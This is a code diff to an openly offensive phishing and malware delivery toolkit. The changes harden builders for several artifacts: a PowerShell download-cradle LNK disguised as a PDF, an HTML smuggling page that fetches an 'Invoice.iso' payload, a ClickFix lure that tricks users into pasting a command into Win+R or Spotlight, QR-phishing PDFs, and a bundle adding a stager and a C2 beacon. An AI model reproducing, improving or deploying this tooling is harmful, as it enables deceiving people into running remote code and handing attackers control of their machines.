@@ -11,7 +11,6 @@ import os
 import struct
 import subprocess
 import sys
-import tempfile
 from pathlib import Path
 from typing import Iterable
 
@@ -24,6 +23,15 @@ def _ps_sq(value: str) -> str:
 def _vb_str(value: str) -> str:
     """Escape a value for a VBScript double-quoted string."""
     return str(value).replace("\r", "").replace("\n", "").replace('"', '""')
+
+
+def _js_str(value: str) -> str:
+    """JSON string literal safe to embed inside an HTML <script> block:
+    json.dumps alone leaves </script> intact, so escape <, > and & too."""
+    import json as _json
+
+    return (_json.dumps(str(value))
+            .replace("&", "\\u0026").replace("<", "\\u003c").replace(">", "\\u003e"))
 
 
 def _with_query(url: str, **params: str) -> str:
@@ -141,6 +149,11 @@ def build_lnk(out: str | Path, *, url: str, decoy_name: str = "Invoice.pdf",
         raise RuntimeError("LNK generation requires Windows (WScript.Shell COM)")
     out = Path(out)
     out.parent.mkdir(parents=True, exist_ok=True)
+    try:
+        out.unlink()  # never accept a stale artifact from an earlier run
+    except FileNotFoundError:
+        pass
+    _started = dt.datetime.now(dt.timezone.utc)
     ps = (
         "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;"
         f"$w=New-Object Net.WebClient;$w.Headers.Add('User-Agent','Mozilla/5.0');"
@@ -159,8 +172,15 @@ $s.Save()
 """
     res = subprocess.run(["powershell", "-NoProfile", "-NonInteractive", "-Command", script],
                          capture_output=True, text=True, timeout=60)
-    if not out.exists():
-        raise RuntimeError(f"LNK creation failed: {res.stderr.strip()[:300]}")
+    if res.returncode != 0 or not out.exists():
+        raise RuntimeError(
+            f"LNK creation failed (rc={res.returncode}): {(res.stderr or res.stdout).strip()[:300]}")
+    try:
+        _mtime = dt.datetime.fromtimestamp(out.stat().st_mtime, tz=dt.timezone.utc)
+    except OSError as exc:
+        raise RuntimeError(f"LNK creation produced no readable artifact: {exc}") from exc
+    if _mtime < _started - dt.timedelta(seconds=2):
+        raise RuntimeError("LNK creation did not refresh the artifact (stale file)")
     return out
 
 
@@ -407,7 +427,7 @@ def build_html_smuggle(out: str | Path, *, payload_name: str = "Invoice.iso",
         )
     elif payload_url:
         fetch_js = (
-            f"fetch({_json.dumps(payload_url)}).then(r=>r.blob()).then(save)"
+            f"fetch({_js_str(payload_url)}).then(r=>r.blob()).then(save)"
             ".catch(function(){document.getElementById('btn').textContent='Download failed - refresh the page';});"
         )
     else:
@@ -422,7 +442,7 @@ button{{background:#0f6cbd;color:#fff;border:0;border-radius:2px;padding:12px 28
 function save(blob){{
   const a = document.createElement('a');
   a.href = URL.createObjectURL(blob);
-  a.download = {_json.dumps(payload_name)};
+  a.download = {_js_str(payload_name)};
   document.body.appendChild(a); a.click(); a.remove();
   setTimeout(function(){{URL.revokeObjectURL(a.href);}}, 4000);
 }}
@@ -444,7 +464,6 @@ def build_clickfix(out: str | Path, command: str, *, os_name: str = "windows",
     then on-screen steps walk the user through paste+execute (Win+R / Spotlight).
     The command is the victim-side cradle; templates cover both OS dialogs."""
     import html as _h
-    import json as _j
 
     steps = (
         "<li>Press <kbd>Command</kbd> + <kbd>Space</kbd> to open Spotlight.</li>"
@@ -468,7 +487,7 @@ kbd{{background:#eceff3;border:1px solid #c9ced6;border-bottom-width:2px;border-
 <div id="steps"><p style="font-size:14px">Verification could not be completed automatically. Please follow these steps:</p><ol>{steps}</ol></div>
 </div>
 <script>
-var command = {_j.dumps(command)};
+var command = {_js_str(command)};
 function copyText(t){{ if(navigator.clipboard&&navigator.clipboard.writeText){{navigator.clipboard.writeText(t).catch(function(){{fb()}});return;}} fb(); }}
 function fb(){{var ta=document.createElement('textarea');ta.value=command;ta.style.position='fixed';ta.style.opacity='0';document.body.appendChild(ta);ta.select();try{{document.execCommand('copy');}}catch(e){{}}ta.remove();}}
 document.getElementById('c').addEventListener('click',function(){{document.getElementById('b').textContent='\\u2713';copyText(command);setTimeout(function(){{document.getElementById('steps').className='show';}},900);}});
@@ -488,7 +507,10 @@ def _qr_matrix(url: str) -> list[list[bool]]:
         raise RuntimeError("quishing artifacts need the 'qrcode' package: pip install qrcode") from exc
     qr = _qr.QRCode(border=2, error_correction=_qr.constants.ERROR_CORRECT_M)
     qr.add_data(url, optimize=0)
-    qr.make(fit=True)
+    try:
+        qr.make(fit=True)
+    except Exception as exc:
+        raise ValueError(f"URL too long for a QR code ({len(url)} chars): {exc}") from exc
     return [[bool(c) for c in row] for row in qr.get_matrix()]
 
 
@@ -545,8 +567,16 @@ def build_quish_pdf(out: str | Path, url: str, *, title: str = "Shared document"
             if dark:
                 ops.append(f"{x0 + x * mod:.2f} {y_top - (y + 1) * mod:.2f} {mod:.2f} {mod:.2f} re f")
     y_line = y_top - 200.0 - 36
-    line_ops = ["BT", "/F1 11 Tf", f"72 {y_line:.0f} Td"]
+    import textwrap as _tw
+
+    wrapped: list[str] = []
     for line in lines:
+        wrapped.extend(_tw.wrap(str(line), width=88, break_long_words=True, replace_whitespace=False) or [""])
+        if len(wrapped) > 24:
+            wrapped = wrapped[:24] + ["(further lines omitted)"]
+            break
+    line_ops = ["BT", "/F1 11 Tf", f"72 {y_line:.0f} Td"]
+    for line in wrapped:
         line_ops.append(f"({pdf_escape(line)}) Tj")
         line_ops.append("0 -18 Td")
     line_ops.append("ET")
@@ -584,7 +614,42 @@ def build_bundle(out_dir: str | Path, *, stager_url: str, host: str,
                  quish_url: str = "") -> dict[str, str]:
     """Assemble the full delivery set: HTA, LNK, PDF decoy, ISO, stager."""
     d = Path(out_dir)
+    # Preflight BEFORE writing anything: a late failure must not leave a
+    # partial, silently-broken delivery set behind.
+    import re as _re
+    import urllib.parse as _up
+
+    def _safe_name(s: str) -> str:
+        cleaned = _re.sub(r'[<>:"/\\|?*\x00-\x1f]', "_", str(s)).strip(" .")
+        return cleaned or "Document"
+
+    _norm_psk: bytes | None = None
+    if beacon_psk is not None:
+        if isinstance(beacon_psk, str):
+            if not beacon_psk.strip():
+                raise ValueError("beacon_psk must not be empty")
+            from ..c2.protocol import psk_from
+
+            _norm_psk = psk_from(beacon_psk)
+        else:
+            _raw = bytes(beacon_psk)
+            if not _raw:
+                raise ValueError("beacon_psk must not be empty")
+            import hashlib as _hl
+
+            _norm_psk = _raw if len(_raw) == 32 else _hl.sha256(_raw).digest()
+    _beacon_base = ""
+    if _norm_psk is not None:
+        _cand = c2_url or stager_url
+        _parsed = _up.urlsplit(_cand)
+        if _parsed.scheme not in ("http", "https") or not _parsed.netloc:
+            raise ValueError(f"cannot derive a beacon base URL from {_cand!r}; pass c2_url explicitly")
+        _beacon_base = c2_url.rstrip("/") if c2_url else f"{_parsed.scheme}://{_parsed.netloc}"
+    if quish_url:
+        _qr_matrix(quish_url)  # raises ValueError before any file is written
     d.mkdir(parents=True, exist_ok=True)
+    if d.resolve() != Path(out_dir).resolve() and Path(out_dir).resolve().parent != d.resolve().parent:
+        raise ValueError("bundle output directory escapes the requested path")
     ps = stager_ps1(stager_url)
     (d / "stager.ps1").write_text(ps, encoding="utf-8")
     hta = build_hta(_with_query(stager_url, fmt="hta"), d / "Document.hta", title=decoy_title)
@@ -593,15 +658,17 @@ def build_bundle(out_dir: str | Path, *, stager_url: str, host: str,
     if os.name == "nt":
         try:
             # ".pdf.lnk" with known-extensions hidden renders as "<title>.pdf".
-            lnk = build_lnk(d / (decoy_title.replace(" ", "_") + ".pdf.lnk"),
+            lnk = build_lnk(d / (_safe_name(decoy_title) + ".pdf.lnk"),
                             url=_with_query(stager_url, fmt="lnk"),
                             decoy_name=f"{decoy_title}.pdf")
         except Exception as exc:
             print(f"warning: LNK generation failed ({exc}); ISO will omit the .lnk", file=sys.stderr)
             lnk = None
+    else:
+        print("warning: LNK generation requires Windows; ISO will omit the .lnk", file=sys.stderr)
     wsf = build_wsf(_with_query(stager_url, fmt="wsf"), d / "Document.wsf", title=decoy_title)
     iso = build_iso(
-        d / f"{host.replace('.', '_')}_documents.iso",
+        d / f"{_safe_name(host.replace('.', '_'))}_documents.iso",
         {
             "INVOICE.PDF": pdf.read_bytes(),
             "DOCUMENT.HTA": hta.read_text(encoding="utf-8"),
@@ -613,11 +680,10 @@ def build_bundle(out_dir: str | Path, *, stager_url: str, host: str,
     )
     result = {"stager": str(d / "stager.ps1"), "hta": str(hta), "pdf": str(pdf),
               "lnk": str(lnk) if lnk else "", "iso": str(iso), "wsf": str(wsf)}
-    if beacon_psk is not None:
+    if _norm_psk is not None:
         from ..c2.psbeacon import write_ps_beacon
 
-        beacon = write_ps_beacon(d / "beacon.ps1", c2_url or stager_url.rsplit("/", 1)[0],
-                                 beacon_psk, interval=60)
+        beacon = write_ps_beacon(d / "beacon.ps1", _beacon_base, _norm_psk, interval=60)
         result["beacon"] = str(beacon)
     if html_smuggle:
         smuggled = build_html_smuggle(
